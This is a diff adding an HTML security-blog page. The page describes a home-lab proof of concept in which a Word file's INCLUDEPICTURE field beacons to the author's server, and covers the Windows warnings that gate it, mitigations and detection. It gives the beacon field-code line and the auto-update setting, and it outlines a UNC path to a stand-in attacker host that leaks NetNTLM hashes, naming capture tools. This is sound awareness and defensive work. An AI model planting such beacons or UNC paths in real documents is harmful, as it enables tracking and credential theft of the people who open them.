@@ -1,0 +1,254 @@
+<!doctype html>
+<html lang="en">
+<head>
+<script async src="/assets/ga.js"></script>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<script>try{var t=localStorage.getItem('theme');if(t==='dark'||t==='light')document.documentElement.dataset.theme=t}catch(e){}</script>
+<title>Document-Based Beaconing — A Benign Proof-of-Concept</title>
+<meta name="description" content="A Word document can act as a network client the moment it opens: a self-hosted lab PoC, the two Windows defences that gated it, and what a red teamer would get next.">
+<link rel="canonical" href="https://sites.maniarnamra.com/learning/document-based-beaconing/">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:opsz,wght@12..96,500..800&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500&display=swap">
+<style>
+:root{
+  --bg:#F2F4F7; --surface:#FFFFFF; --surface2:#E8EDF3; --ink:#14202B; --muted:#56667A; --line:#D0D8E1;
+  --brand:#2A4BD7; --brand-soft:#E3E9FC; --on-brand:#FFFFFF;
+  --font-display:"Bricolage Grotesque","Trebuchet MS",system-ui,sans-serif;
+  --font-body:"IBM Plex Sans",system-ui,-apple-system,"Segoe UI",sans-serif;
+  --font-mono:"IBM Plex Mono",ui-monospace,Menlo,Consolas,monospace;
+  color-scheme:light;
+}
+@media (prefers-color-scheme:dark){
+  :root:not([data-theme="light"]){
+    --bg:#0E151D; --surface:#16202B; --surface2:#1F2C3A; --ink:#E7EDF3; --muted:#9DAEBF; --line:#2C3B4B;
+    --brand:#86A2FF; --brand-soft:#1D2A4F; --on-brand:#0E151D;
+    color-scheme:dark;
+  }
+}
+:root[data-theme="dark"]{
+  --bg:#0E151D; --surface:#16202B; --surface2:#1F2C3A; --ink:#E7EDF3; --muted:#9DAEBF; --line:#2C3B4B;
+  --brand:#86A2FF; --brand-soft:#1D2A4F; --on-brand:#0E151D;
+  color-scheme:dark;
+}
+*{box-sizing:border-box}
+html{scroll-padding-top:24px}
+body{margin:0;background:var(--bg);color:var(--ink);font-family:var(--font-body);font-size:17px;line-height:1.65;padding:0 20px}
+.wrap{max-width:800px;margin-inline:auto;padding-bottom:96px}
+a{color:var(--brand);text-decoration-thickness:1px;text-underline-offset:2px}
+h1,h2,h3{font-family:var(--font-display);line-height:1.12;text-wrap:balance;margin:0}
+h1{font-size:clamp(2.1rem,6vw,3.2rem);font-weight:750;letter-spacing:-.02em}
+h2{font-size:clamp(1.5rem,3.4vw,2rem);font-weight:700;letter-spacing:-.01em;margin-bottom:.75rem}
+h3{font-size:1.05rem;font-weight:650;margin:1.9rem 0 .4rem}
+p{margin:0 0 1em}
+.hero{padding:64px 0 8px}
+.eyebrow{font-size:.75rem;letter-spacing:.12em;text-transform:uppercase;color:var(--muted);font-weight:600;margin-bottom:.9rem}
+.lead{font-size:1.2rem;color:var(--muted);margin-top:1.1rem;max-width:60ch}
+.meta{font-size:.88rem;color:var(--muted);margin-top:.4rem}
+nav.toc{display:flex;flex-wrap:wrap;gap:8px;margin-top:1.5rem}
+nav.toc a{font-size:.83rem;text-decoration:none;color:var(--ink);background:var(--surface);border:1px solid var(--line);padding:5px 12px;border-radius:999px}
+nav.toc a:hover{border-color:var(--brand)}
+section{padding-top:44px;margin-top:44px;border-top:1px solid var(--line)}
+section:first-of-type{border-top:none;margin-top:0;padding-top:20px}
+.callout{background:var(--brand-soft);border-radius:12px;padding:18px 20px;margin:1.4rem 0 0}
+.callout h2{font-size:1.05rem;font-weight:650;font-family:var(--font-body);letter-spacing:.02em;margin-bottom:.6rem}
+.callout ul{margin:0;padding-left:1.1rem}
+.callout li{margin-bottom:.55em}
+.callout li:last-child{margin-bottom:0}
+code{font-family:var(--font-mono);font-size:.86em;background:var(--surface2);padding:.1em .35em;border-radius:4px;overflow-wrap:anywhere}
+pre{background:var(--surface2);border:1px solid var(--line);border-radius:10px;padding:14px 16px;overflow-x:auto;margin:1.2rem 0}
+pre code{background:none;padding:0;font-size:.84rem;line-height:1.55;display:block;white-space:pre}
+figure{margin:1.8rem 0}
+figure img{display:block;width:100%;height:auto;border:1px solid var(--line);border-radius:10px;background:var(--surface)}
+figcaption{font-size:.85rem;color:var(--muted);margin-top:.65rem;line-height:1.5}
+blockquote.ui{margin:1.2rem 0;padding:12px 16px;background:var(--surface);border-left:3px solid var(--brand);border-radius:0 8px 8px 0;font-size:.95rem}
+blockquote.ui p{margin:0}
+.tbl-scroll{overflow-x:auto;margin:1.2rem 0}
+table{border-collapse:collapse;width:100%;font-size:.92rem}
+th,td{text-align:left;padding:10px 12px;border-bottom:1px solid var(--line);vertical-align:top}
+th{font-size:.74rem;letter-spacing:.07em;text-transform:uppercase;color:var(--muted);font-weight:600;white-space:nowrap}
+td:first-child{white-space:nowrap;font-weight:600}
+ul,ol{padding-left:1.25rem}
+li{margin-bottom:.5em}
+.note{font-size:.9rem;color:var(--muted)}
+footer{margin-top:56px;padding-top:20px;border-top:1px solid var(--line);font-size:.88rem;color:var(--muted)}
+footer p{margin:0 0 .4em}
+</style>
+</head>
+<body>
+<main class="wrap">
+
+<header class="hero">
+  <p class="eyebrow">Learning · security</p>
+  <h1>Document-Based Beaconing</h1>
+  <p class="lead">Two clicks stood between a Word file and a server I controlled. Everything below ran on my own laptop and my own home network.</p>
+  <p class="meta">12 December 2026 · home lab · 7 min read</p>
+  <nav class="toc" aria-label="Sections">
+    <a href="#idea">The idea</a>
+    <a href="#how">How it works</a>
+    <a href="#built">What I built</a>
+    <a href="#windows">What happened on Windows</a>
+    <a href="#learned">What I understood</a>
+    <a href="#attacker">What an attacker would get</a>
+    <a href="#defend">Mitigations and detection</a>
+    <a href="#scope">Scope and ethics</a>
+  </nav>
+</header>
+
+<section>
+  <div class="callout">
+    <h2>At a glance</h2>
+    <ul>
+      <li>A <code>.docx</code> is a ZIP of XML. One field, <code>INCLUDEPICTURE</code>, makes Word fetch an image from a URL when the document opens, which turns any document into a tracking pixel.</li>
+      <li>The modern stack held the beacon twice, Protected View and then a field-update security notice, and only let it through after I clicked past both, by hand.</li>
+      <li>I stopped before the dangerous variant: a UNC path (a <code>\\server\share</code> network path) resolved over SMB (the Windows file-sharing protocol), which can leak the opener's NetNTLM authentication hash. That line turns an awareness demo into a weapon, so the PoC does not implement it.</li>
+    </ul>
+  </div>
+</section>
+
+<section id="idea">
+  <h2>The idea</h2>
+  <p>"It is just a Word document" is one of the most dangerous assumptions in everyday security hygiene. People open documents without a second thought. I wanted to show that any Office file can act as a network client the instant it is opened, and understand what stops it on a patched machine.</p>
+  <p>The goal was never to attack anything, but to learn both sides: how the primitive works down to the XML, and what Windows and Office do about it. What a defender would see, and which settings make the protection mandatory.</p>
+  <p>Technique family: remote content injection via Office field codes (<code>INCLUDEPICTURE</code>), used for document-based beaconing and tracking-pixel-style callbacks.</p>
+  <p>Closest ATT&amp;CK mappings: <a href="https://attack.mitre.org/techniques/T1221/">T1221, Template Injection</a> for the document-reaches-out primitive, which is defined around remote template references rather than image fields, so it is the nearest bucket rather than an exact fit; and <a href="https://attack.mitre.org/techniques/T1204/002/">T1204.002, User Execution: Malicious File</a> for the click-through that lets it fire.</p>
+</section>
+
+<section id="how">
+  <h2>How it works</h2>
+  <p>Unzip the file and four parts matter:</p>
+  <div class="tbl-scroll">
+    <table>
+      <thead><tr><th>Part</th><th>What it holds</th></tr></thead>
+      <tbody>
+        <tr><td><code>[Content_Types].xml</code></td><td>Manifest of what parts exist</td></tr>
+        <tr><td><code>word/document.xml</code></td><td>Body text, formatting, and any field codes</td></tr>
+        <tr><td><code>word/media/</code></td><td>Embedded images, stored as plain files</td></tr>
+        <tr><td><code>word/_rels/</code></td><td>Relationship files: links to other parts and to external resources</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <p>The whole PoC is a single line of XML dropped into <code>word/document.xml</code>:</p>
+  <pre><code>INCLUDEPICTURE "http://&lt;my-server&gt;:8000/beacon.png" \d \* MERGEFORMATINET</code></pre>
+  <ul>
+    <li><code>INCLUDEPICTURE</code> fetches an image from a location and displays it.</li>
+    <li><code>\d</code> keeps the link, not the image data, so every field update goes back to the URL. That is what turns a picture into a beacon.</li>
+    <li><code>\* MERGEFORMATINET</code> preserves formatting across updates.</li>
+  </ul>
+  <p>A companion setting, <code>&lt;w:updateFields w:val="true"/&gt;</code> in <code>word/settings.xml</code> (the file equivalent of File, Options, Advanced, "Update automatic links at open"), asks Word to refresh the field, and fire the fetch, when the document opens.</p>
+</section>
+
+<section id="built">
+  <h2>What I built</h2>
+  <ul>
+    <li><code>server.py</code>: a stdlib HTTP server that logs each request (address, path, user agent, timestamp), then returns <code>beacon.png</code>. Bound to <code>0.0.0.0:8000</code> so the Windows machine on my home network could reach it. Own demo box only.</li>
+    <li><code>doc-beaconing-poc.docx</code>: the phone-home document, holding the <code>INCLUDEPICTURE</code> field and <code>updateFields=true</code>.</li>
+    <li><code>beacon.png</code>: instead of an invisible 1x1 pixel, the server returns a loud "YOU'VE BEEN BEACONED, SECURITY AWARENESS TEST" banner.</li>
+  </ul>
+  <figure>
+    <img src="images/beacon-banner.png" width="900" height="560" alt="A dark banner reading You've been beaconed, with the line: this document phoned home to a server after you clicked past two warnings.">
+    <figcaption>The awareness banner the server returns.</figcaption>
+  </figure>
+  <p>The payload is deliberately self-announcing. A real attacker wants silence; an awareness PoC wants the opposite: large letters saying what happened and that nothing was stolen.</p>
+</section>
+
+<section id="windows">
+  <h2>What happened on Windows</h2>
+  <p>Tested on a current Windows 11 and Microsoft 365 machine. The modern stack held the beacon and only let it through after two explicit human decisions.</p>
+  <p>I copied the <code>.docx</code> over to the Windows machine as a download, so Windows tagged it with <a href="https://support.microsoft.com/en-us/help/883260">Mark-of-the-Web</a>, a zone marker stored in an NTFS alternate data stream, meaning "this file came from outside". That tag arms both defenses.</p>
+
+  <h3>Layer 1: Protected View</h3>
+  <p>Because the file carried Mark-of-the-Web, Office opened it in Protected View, a read-only sandbox where fields do not update at all.</p>
+  <figure>
+    <img src="images/01-protected-view.jpg" width="1600" height="895" alt="Microsoft Word showing the yellow Protected View bar across the top of the document.">
+    <figcaption>The document opens read-only in a sandbox.</figcaption>
+  </figure>
+  <blockquote class="ui"><p>"PROTECTED VIEW, Be careful, files from the Internet can contain viruses. Unless you need to edit, it is safer to stay in Protected View."</p></blockquote>
+  <p>At this point, the beacon cannot fire.</p>
+
+  <h3>Layer 2: the field-update security notice</h3>
+  <p>Only after clicking Enable Editing does Word consider updating fields, and even then it stops and asks, naming the exact mechanism:</p>
+  <figure>
+    <img src="images/02-security-notice.jpg" width="579" height="333" alt="Microsoft Word Security Notice dialog: this document contains fields that can share data with external files and websites.">
+    <figcaption>Word names the mechanism before anything is fetched.</figcaption>
+  </figure>
+  <blockquote class="ui"><p>"Microsoft Office has identified a potential security concern. This document contains fields that can share data with external files and websites."</p></blockquote>
+  <p>Until the user clicks Yes, nothing is fetched.</p>
+
+  <h3>The payoff</h3>
+  <p>Only after leaving Protected View and clicking Yes on the security notice does the field update, fetch the image, and render it. The server logs the hit at that exact moment:</p>
+  <figure>
+    <img src="images/03-beaconed-render.jpg" width="1600" height="912" alt="The beacon banner rendered inside a Word document after the user consented through both warnings.">
+    <figcaption>The banner rendered in Word after the user consented through both warnings.</figcaption>
+  </figure>
+  <p class="note">Client addresses are redacted; the rest of the line is verbatim from the lab run.</p>
+  <pre><code>[2026-12-xx xx:xx:xx] 192.168.x.xx GET /beacon.png UA=Mozilla/...</code></pre>
+  <p>That single line, client address, timestamp, Office and OS fingerprint, is the entire intelligence payload of this technique. No code ran on the Windows machine.</p>
+</section>
+
+<section id="learned">
+  <h2>What I understood</h2>
+  <p>Why did a primitive this simple need two clicks? Four answers:</p>
+  <ol>
+    <li>The primitive is real. No macros, no exploit, no code execution: a plain document genuinely acts as a network client.</li>
+    <li>The attack almost never changes; the defenses do. What stopped me was not luck, but two layered controls, each added over the years in response to this class of attack.</li>
+    <li>Patch level and default configuration are the real protection. On a fully patched, default Windows 11 and Microsoft 365 box this is a non-event unless the user clicks through clear warnings. The danger lives on old or misconfigured software where those controls are absent or disabled.</li>
+    <li>"Caught by Microsoft" is the success case for an awareness PoC. It proves the mitigations in a real environment instead of asserting them.</li>
+  </ol>
+</section>
+
+<section id="attacker">
+  <h2>What an attacker would get</h2>
+  <p>Nothing beyond the HTTP callback was built. These are the paths an attacker would take next, and what each returns:</p>
+  <div class="tbl-scroll">
+    <table>
+      <thead><tr><th>Path</th><th>What the attacker gets</th><th>Status</th></tr></thead>
+      <tbody>
+        <tr><td>HTTP beacon</td><td>Client address, timestamp, Word and OS user agent, and how many times the document was opened</td><td>Built. Confirms who opened the file, on which build, from which network</td></tr>
+        <tr><td>UNC over SMB</td><td>The opener's NetNTLM challenge-response, which can be cracked offline or relayed to another host</td><td>Not built. This is credential theft</td></tr>
+        <tr><td>Code execution</td><td>Nothing through this primitive. No macro runs and no file content leaves</td><td>Not built. Out of scope</td></tr>
+        <tr><td>Silent fire</td><td>A beacon with no user interaction, by suppressing both warnings</td><td>Not built. That is detection evasion</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <p>Swap the <code>http://</code> URL for a UNC path, <code>\\attacker-server\share\file</code>. When Windows resolves it, it attempts SMB authentication to the remote host: the client proves it knows the password by sending a challenge-response value derived from it, which the server captures and attacks offline, with no prompt shown. Attackers collect it with a listener such as <a href="https://github.com/lgandx/Responder">Responder</a> or <a href="https://github.com/Kevin-Robertson/Inveigh">Inveigh</a>, then try to crack or relay it. <a href="https://www.netspi.com/blog/technical-blog/network-pentesting/microsoft-word-unc-path-injection-image-linking/">NetSPI documented the image-linking version</a> in 2018, and Metasploit ships <code>auxiliary/server/capture/smb</code> for the capture side.</p>
+  <p>I stopped at the benign HTTP callback on purpose. The UNC/SMB step produces a working credential-theft payload regardless of whose infrastructure it points at. Against a patched Windows and Office machine the benign technique is loud and well-contained; making it dangerous needs an old or misconfigured target, or a line I will not cross.</p>
+</section>
+
+<section id="defend">
+  <h2>Mitigations and detection</h2>
+
+  <h3>Prevent</h3>
+  <p>Patching alone buys most of the defense, because Protected View and the field-update prompt are on by default: keeping Office and Windows current means you are not running a build where those controls are missing or broken. The remaining gap is policy. Disable automatic field and link updates ("Update automatic links at open") and force Protected View for untrusted zones, both by Group Policy. Two more are worth scanning for:</p>
+  <ul>
+    <li>Block outbound SMB (TCP 445) to the internet at the network edge. This kills the internet-facing NetNTLM leak; internal SMB still resolves.</li>
+    <li>Enforce NTLM relay and signing protections (SMB signing, restrict NTLM) so a leaked hash is harder to abuse.</li>
+  </ul>
+
+  <h3>Detect</h3>
+  <p>The signature is outbound HTTP or SMB from <code>WINWORD.EXE</code> to an unusual host immediately after a document opens. In <a href="https://learn.microsoft.com/en-us/windows/security/operating-system-security/sysmon/sysmon-events">Sysmon</a> (Event ID 3, network connection) or an endpoint detection and response (EDR) tool, that shows up as a network connection parented by an Office process.</p>
+
+  <h3>Mindset</h3>
+  <p>Any Office file is a network client the moment it opens. Build threat models and phishing-awareness training around that.</p>
+</section>
+
+<section id="scope">
+  <h2>Scope and ethics</h2>
+  <ul>
+    <li>Built on my Mac, which acted as the lab server (<code>192.168.x.x</code>, running <code>server.py</code>), and tested by opening the document on a separate Windows 11 machine on the same home network.</li>
+    <li>No external services, no company networks, no third-party systems were contacted.</li>
+    <li>No credentials were captured; the dangerous UNC/SMB variant was not implemented.</li>
+    <li>Purpose: personal education and security awareness, understanding offense to defend.</li>
+  </ul>
+  <p>The primitive is still live in every Word document you open. What changed is that the modern stack asks first, and now you know what those two dialogs are for.</p>
+</section>
+
+<footer>
+  <p><a href="/learning/">More learning pages</a> · <a href="/">sites.maniarnamra.com</a></p>
+  <p>Built and tested on my own hardware. Addresses redacted.</p>
+</footer>
+
+</main>
+</body>
+</html>
